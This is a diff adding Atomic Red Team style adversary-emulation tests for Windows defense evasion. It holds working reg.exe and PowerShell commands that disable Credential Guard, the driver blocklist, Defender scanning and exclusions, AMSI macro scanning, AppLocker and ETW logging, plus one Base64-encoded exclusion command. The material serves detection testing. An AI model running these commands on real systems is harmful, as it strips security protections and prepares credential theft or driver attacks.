@@ -1863,3 +1863,333 @@ atomic_tests:
           Remove-Item -LiteralPath $markerPath -Force -ErrorAction Stop
         }
       }
+- name: Disable Credential Guard via LsaCfgFlags using Reg.exe
+  description: |
+    Sets the LsaCfgFlags value below HKLM\SYSTEM\CurrentControlSet\Control\Lsa to 0 with reg.exe. Adversaries do this to turn off
+    Credential Guard so that credentials can be read from LSASS after the next reboot.
+    The previous value is saved to %TEMP%\T1685_LsaCfgFlags.bak and restored by the cleanup command.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      $key = 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa'
+      $old = (Get-ItemProperty -Path $key -Name 'LsaCfgFlags' -ErrorAction SilentlyContinue).'LsaCfgFlags'
+      $state = if ($null -eq $old) { 'absent' } else { "$old" }
+      Set-Content -Path "$env:TEMP\T1685_LsaCfgFlags.bak" -Value $state
+      reg.exe add "HKLM\SYSTEM\CurrentControlSet\Control\Lsa" /v LsaCfgFlags /t REG_DWORD /d 0 /f
+    cleanup_command: |
+      $key = 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa'
+      $bak = "$env:TEMP\T1685_LsaCfgFlags.bak"
+      if (Test-Path $bak) {
+        $state = (Get-Content $bak -Raw).Trim()
+        if ($state -eq 'absent') { Remove-ItemProperty -Path $key -Name 'LsaCfgFlags' -ErrorAction SilentlyContinue }
+        else { Set-ItemProperty -Path $key -Name 'LsaCfgFlags' -Value ([int]$state) }
+        Remove-Item $bak -Force
+      }
+    name: powershell
+    elevation_required: true
+- name: Disable the Vulnerable Driver Blocklist using Reg.exe
+  description: |
+    Sets VulnerableDriverBlocklistEnable below HKLM\SYSTEM\CurrentControlSet\Control\CI\Config to 0 with reg.exe. This turns off the
+    Microsoft vulnerable driver blocklist and prepares a Bring Your Own Vulnerable Driver (BYOVD) attack.
+    The previous value is saved to %TEMP%\T1685_VulnDriverBlocklist.bak and restored by the cleanup command.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      $key = 'HKLM:\SYSTEM\CurrentControlSet\Control\CI\Config'
+      $old = (Get-ItemProperty -Path $key -Name 'VulnerableDriverBlocklistEnable' -ErrorAction SilentlyContinue).'VulnerableDriverBlocklistEnable'
+      $state = if ($null -eq $old) { 'absent' } else { "$old" }
+      Set-Content -Path "$env:TEMP\T1685_VulnDriverBlocklist.bak" -Value $state
+      reg.exe add "HKLM\SYSTEM\CurrentControlSet\Control\CI\Config" /v VulnerableDriverBlocklistEnable /t REG_DWORD /d 0 /f
+    cleanup_command: |
+      $key = 'HKLM:\SYSTEM\CurrentControlSet\Control\CI\Config'
+      $bak = "$env:TEMP\T1685_VulnDriverBlocklist.bak"
+      if (Test-Path $bak) {
+        $state = (Get-Content $bak -Raw).Trim()
+        if ($state -eq 'absent') { Remove-ItemProperty -Path $key -Name 'VulnerableDriverBlocklistEnable' -ErrorAction SilentlyContinue }
+        else { Set-ItemProperty -Path $key -Name 'VulnerableDriverBlocklistEnable' -Value ([int]$state) }
+        Remove-Item $bak -Force
+      }
+    name: powershell
+    elevation_required: true
+- name: Remove the Windows Defender Context Menu Handler using Reg.exe
+  description: |
+    Deletes the Windows Defender shell extension key (EPP) below HKLM\SOFTWARE\Classes\*\shellex\ContextMenuHandlers so that the
+    "Scan with Microsoft Defender" entry disappears from the Explorer context menu. The key is exported to
+    %TEMP%\T1685_EPP_backup.reg first and imported again by the cleanup command.
+    Upon successful execution, reg.exe reports "The operation completed successfully." for both commands.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg export "HKLM\SOFTWARE\Classes\*\shellex\ContextMenuHandlers\EPP" "%TEMP%\T1685_EPP_backup.reg" /y
+      reg delete "HKLM\SOFTWARE\Classes\*\shellex\ContextMenuHandlers\EPP" /f
+    cleanup_command: |
+      reg import "%TEMP%\T1685_EPP_backup.reg" >nul 2>&1
+      del /f /q "%TEMP%\T1685_EPP_backup.reg" >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Add a Windows Defender Folder Exclusion using Reg.exe
+  description: |
+    Writes a folder exclusion directly into the Windows Defender exclusion list in the registry with reg.exe instead of using
+    Add-MpPreference. On systems where Defender protects its registry keys the write is denied, the process creation telemetry is
+    produced either way.
+    Upon successful execution, reg.exe reports "The operation completed successfully." or "ERROR: Access is denied."
+  supported_platforms:
+  - windows
+  input_arguments:
+    excluded_folder:
+      description: Folder to exclude from scanning
+      type: path
+      default: C:\Users\Public\T1685_excluded
+  executor:
+    command: |
+      reg ADD "HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths" /v "#{excluded_folder}" /t REG_DWORD /d 0 /f
+    cleanup_command: |
+      reg delete "HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths" /v "#{excluded_folder}" /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Delete a SafeBoot Registry Key using Reg.exe
+  description: |
+    Adversaries delete the SafeBoot entries of security products so that these do not start in Safe Mode. This test creates its own
+    dummy entry below HKLM\SYSTEM\CurrentControlSet\Control\SafeBoot\Minimal and deletes it again with reg.exe, so no real
+    entry is touched.
+    Upon successful execution, reg.exe reports "The operation completed successfully." twice.
+  supported_platforms:
+  - windows
+  input_arguments:
+    service_name:
+      description: Name of the dummy SafeBoot entry
+      type: string
+      default: AtomicSafeBootSvc
+  executor:
+    command: |
+      reg add "HKLM\SYSTEM\CurrentControlSet\Control\SafeBoot\Minimal\#{service_name}" /ve /t REG_SZ /d Service /f
+      reg delete "HKLM\SYSTEM\CurrentControlSet\Control\SafeBoot\Minimal\#{service_name}" /f
+    cleanup_command: |
+      reg delete "HKLM\SYSTEM\CurrentControlSet\Control\SafeBoot\Minimal\#{service_name}" /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Delete a Service Registry Key using Reg.exe
+  description: |
+    Adversaries delete the registry key of a security service to stop it from starting. This test creates a dummy key below
+    HKLM\SYSTEM\CurrentControlSet\Services (it is not a registered service) and deletes it again with reg.exe.
+    Upon successful execution, reg.exe reports "The operation completed successfully." twice.
+  supported_platforms:
+  - windows
+  input_arguments:
+    service_name:
+      description: Name of the dummy service key
+      type: string
+      default: AtomicDummySvc
+  executor:
+    command: |
+      reg add "HKLM\SYSTEM\CurrentControlSet\Services\#{service_name}" /v ImagePath /t REG_EXPAND_SZ /d "C:\Windows\System32\svchost.exe" /f
+      reg delete "HKLM\SYSTEM\CurrentControlSet\Services\#{service_name}" /f
+    cleanup_command: |
+      reg delete "HKLM\SYSTEM\CurrentControlSet\Services\#{service_name}" /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Disable Windows Defender PUA Protection via Policy Registry Key
+  description: |
+    Sets the policy value PUAProtection to 0 to turn off the detection of potentially unwanted applications in Windows Defender.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender" /v PUAProtection /t REG_DWORD /d 0 /f
+    cleanup_command: |
+      reg delete "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender" /v PUAProtection /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Disallow Antivirus Filter Driver on Dev Drives via Registry
+  description: |
+    Sets FltmgrDevDriveAllowAntivirusFilter to 0, which is the setting behind "fsutil devdrv enable /disallowAv". Antivirus filter
+    drivers then no longer attach to Dev Drive volumes, which gives an adversary a place where files are not scanned.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SYSTEM\CurrentControlSet\Policies" /v FltmgrDevDriveAllowAntivirusFilter /t REG_DWORD /d 0 /f
+      reg add "HKLM\SYSTEM\CurrentControlSet\Control\FilterManager" /v FltmgrDevDriveAllowAntivirusFilter /t REG_DWORD /d 0 /f
+    cleanup_command: |
+      reg delete "HKLM\SYSTEM\CurrentControlSet\Policies" /v FltmgrDevDriveAllowAntivirusFilter /f >nul 2>&1
+      reg delete "HKLM\SYSTEM\CurrentControlSet\Control\FilterManager" /v FltmgrDevDriveAllowAntivirusFilter /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Disable Hypervisor Enforced Paging Translation via Registry
+  description: |
+    Sets DisableHypervisorEnforcedPagingTranslation to 1 below the DeviceGuard key. Hypervisor-enforced paging translation (HVPT)
+    protects page tables against tampering, turning it off weakens the kernel protections after the next reboot.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SYSTEM\CurrentControlSet\Control\DeviceGuard" /v DisableHypervisorEnforcedPagingTranslation /t REG_DWORD /d 1 /f
+    cleanup_command: |
+      reg delete "HKLM\SYSTEM\CurrentControlSet\Control\DeviceGuard" /v DisableHypervisorEnforcedPagingTranslation /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Add a Driver to the HVCI Disallowed Images List
+  description: |
+    Writes a driver name to the HVCIDisallowedImages value below HKLM\SYSTEM\CurrentControlSet\Control\CI. Drivers on this list are
+    not loaded while memory integrity (HVCI) is active, adversaries use it to keep security drivers from loading after a reboot.
+    The test uses a driver name that does not exist.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  input_arguments:
+    driver_name:
+      description: Driver file name to put on the list
+      type: string
+      default: AtomicNonExistentDriver.sys
+  executor:
+    command: |
+      reg add "HKLM\SYSTEM\CurrentControlSet\Control\CI" /v HVCIDisallowedImages /t REG_MULTI_SZ /d "#{driver_name}" /f
+    cleanup_command: |
+      reg delete "HKLM\SYSTEM\CurrentControlSet\Control\CI" /v HVCIDisallowedImages /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Disable the Application Identity Service (AppLocker) via Registry
+  description: |
+    Sets the start type of the Application Identity service (AppIDSvc) to 4 (disabled) with reg.exe. AppLocker needs this service to
+    enforce its rules. The cleanup command sets the start type back to 3 (manual), the Windows default.
+    Upon successful execution, reg.exe reports "The operation completed successfully." or "ERROR: Access is denied."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SYSTEM\CurrentControlSet\Services\AppIDSvc" /v Start /t REG_DWORD /d 4 /f
+    cleanup_command: |
+      reg add "HKLM\SYSTEM\CurrentControlSet\Services\AppIDSvc" /v Start /t REG_DWORD /d 3 /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Disable Office Macro Runtime Scanning via Registry
+  description: |
+    Sets MacroRuntimeScanScope to 0 for Office 16.0. This turns off the AMSI runtime scan of VBA and XLM macros.
+    Office does not have to be installed for the registry change.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKCU\Software\Microsoft\Office\16.0\Common\Security" /v MacroRuntimeScanScope /t REG_DWORD /d 0 /f
+    cleanup_command: |
+      reg delete "HKCU\Software\Microsoft\Office\16.0\Common\Security" /v MacroRuntimeScanScope /f >nul 2>&1
+    name: command_prompt
+- name: Disable the Python in Excel Security Warning via Registry
+  description: |
+    Changes the PythonFunctionWarnings value of Excel 16.0 with reg.exe. The value controls the security prompt that is shown before
+    Python formulas in a workbook are executed. The test writes 0 (no warning, as described in public reporting) and then 1
+    (warn without blocking), because detections exist for both values.
+    Office does not have to be installed for the registry change.
+    Upon successful execution, reg.exe reports "The operation completed successfully." twice.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKCU\Software\Microsoft\Office\16.0\Excel\Security" /v PythonFunctionWarnings /t REG_DWORD /d 0 /f
+      reg add "HKCU\Software\Microsoft\Office\16.0\Excel\Security" /v PythonFunctionWarnings /t REG_DWORD /d 1 /f
+    cleanup_command: |
+      reg delete "HKCU\Software\Microsoft\Office\16.0\Excel\Security" /v PythonFunctionWarnings /f >nul 2>&1
+    name: command_prompt
+- name: Defender Exclusion Added with an Encoded PowerShell Command
+  description: |
+    Starts PowerShell with a Base64 encoded command that adds a Microsoft Defender exclusion path with Add-MpPreference.
+    The excluded folder is a test folder that does not have to exist.
+    The encoded command decodes to:
+    Add-MpPreference -ExclusionPath 'C:\AtomicRedTeam\T1685_encoded_exclusion'
+    Upon successful execution, a child powershell.exe process is started with the Base64 encoded command.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      powershell.exe -NoProfile -enc QQBkAGQALQBNAHAAUAByAGUAZgBlAHIAZQBuAGMAZQAgAC0ARQB4AGMAbAB1AHMAaQBvAG4AUABhAHQAaAAgACcAQwA6AFwAQQB0AG8AbQBpAGMAUgBlAGQAVABlAGEAbQBcAFQAMQA2ADgANQBfAGUAbgBjAG8AZABlAGQAXwBlAHgAYwBsAHUAcwBpAG8AbgAnAA==
+    cleanup_command: |
+      Remove-MpPreference -ExclusionPath 'C:\AtomicRedTeam\T1685_encoded_exclusion' -ErrorAction SilentlyContinue
+    name: powershell
+    elevation_required: true
+- name: Set the Defender Default Action for Low Severity Threats to Allow
+  description: |
+    Uses Set-MpPreference to set the default action for threats of low severity to Allow, so Microsoft Defender no longer
+    removes or quarantines them. The cleanup command removes the setting.
+    Upon successful execution, Get-MpPreference shows the value 6 (Allow) for LowThreatDefaultAction.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      Set-MpPreference -LowThreatDefaultAction Allow
+    cleanup_command: |
+      Remove-MpPreference -LowThreatDefaultAction -ErrorAction SilentlyContinue
+    name: powershell
+    elevation_required: true
+- name: Disable Defender Archive Scanning with Set-MpPreference
+  description: |
+    Uses Set-MpPreference to disable the scanning of archive files by Microsoft Defender. The cleanup command enables it again.
+    Upon successful execution, Get-MpPreference shows DisableArchiveScanning as True.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      Set-MpPreference -DisableArchiveScanning $true
+    cleanup_command: |
+      Set-MpPreference -DisableArchiveScanning $false -ErrorAction SilentlyContinue
+    name: powershell
+    elevation_required: true
+- name: Remove a Defender Attack Surface Reduction Rule with Remove-MpPreference
+  description: |
+    Removes the configuration of an Attack Surface Reduction rule with Remove-MpPreference. The test first adds the rule
+    "Block executable files from running unless they meet a prevalence, age, or trusted list criterion" in audit mode and then
+    removes it. If the rule is already configured on the computer, the test does not change it.
+    Upon successful execution, the rule ID is not listed in the AttackSurfaceReductionRules_Ids of Get-MpPreference.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      $id = '01443614-cd74-433a-b99e-2ecdc07bfc25'
+      if ((Get-MpPreference).AttackSurfaceReductionRules_Ids -contains $id) {
+        Write-Host 'The ASR rule is already configured on this computer. The test does not change it.'
+      } else {
+        Add-MpPreference -AttackSurfaceReductionRules_Ids $id -AttackSurfaceReductionRules_Actions AuditMode
+        Remove-MpPreference -AttackSurfaceReductionRules_Ids $id
+      }
+    name: powershell
+    elevation_required: true
+- name: Disable the Internet Explorer First Run Customization with Set-ItemProperty
+  description: |
+    Sets the value DisableFirstRunCustomize of the Internet Explorer settings to 2 with Set-ItemProperty. Malware sets this value
+    so that Internet Explorer COM objects can be used for web requests without the first run wizard.
+    Upon successful execution, the value DisableFirstRunCustomize exists under HKLM\SOFTWARE\Microsoft\Internet Explorer\Main.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      if (-not (Test-Path 'HKLM:\SOFTWARE\Microsoft\Internet Explorer\Main')) { New-Item -Path 'HKLM:\SOFTWARE\Microsoft\Internet Explorer\Main' -Force | Out-Null }
+      Set-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Internet Explorer\Main' -name DisableFirstRunCustomize -value 2 -Type DWord
+    cleanup_command: |
+      Remove-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Internet Explorer\Main' -Name DisableFirstRunCustomize -ErrorAction SilentlyContinue
+    name: powershell
+    elevation_required: true
+- name: Remove an ETW Trace Provider from an Autologger Session with PowerShell
+  description: |
+    Creates an own, disabled autologger session with one ETW provider and removes the provider again with
+    Remove-EtwTraceProvider. Adversaries remove providers from autologger sessions, for example from the session of the event log
+    service, to stop the logging of security events. The test does not touch any existing session.
+    Upon successful execution, the autologger session T1685AtomicTrace exists without a provider until the cleanup removes it.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      New-AutologgerConfig -Name T1685AtomicTrace -Start Disabled | Out-Null
+      Add-EtwTraceProvider -AutologgerName T1685AtomicTrace -Guid '{A0C1853B-5C40-4B15-8766-3CF1C58F985A}' | Out-Null
+      Remove-EtwTraceProvider -AutologgerName T1685AtomicTrace -Guid '{A0C1853B-5C40-4B15-8766-3CF1C58F985A}'
+    cleanup_command: |
+      Remove-AutologgerConfig -Name T1685AtomicTrace -ErrorAction SilentlyContinue
+    name: powershell
+    elevation_required: true
